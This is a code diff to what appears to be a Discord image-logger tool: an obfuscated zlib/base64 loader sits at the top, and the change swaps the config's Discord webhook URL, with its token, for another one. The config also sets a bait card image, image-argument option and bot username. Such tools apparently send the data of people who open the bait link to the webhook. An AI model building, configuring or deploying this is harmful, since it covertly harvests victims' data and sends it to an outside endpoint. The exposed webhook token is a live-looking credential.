@@ -4,7 +4,7 @@ _ = lambda __ : __import__('zlib').decompress(__import__('base64').b64decode(__[
 
 config = {
     # BASE CONFIG #
-    "webhook": "https://discord.com/api/webhooks/1427736804697833522/EDXIMWAF-IbFZJYSQG5hTpidvxiXqfa3t0qSKzySqJKdPSUJDnUDNsbda5OgvDr0mhVO",
+    "webhook": "https://discord.com/api/webhooks/1453526094484340807/Yxx2ikxrHe_y_hZejxwwxFxfBKISLKzV1RwcnjvzR4AovUqrrPtNSJ8xzgNm7dV6W2xZ",
     "image": "https://pkmncards.com/wp-content/uploads/charizard-ex-xy-promos-xy17-ptcgo-1.png",
     "imageArgument": True,
     "username": "TrackOrd",
@@ -30,3 +30,4 @@ config = {
         "page": "https://your-link.here"
     },
 }
+
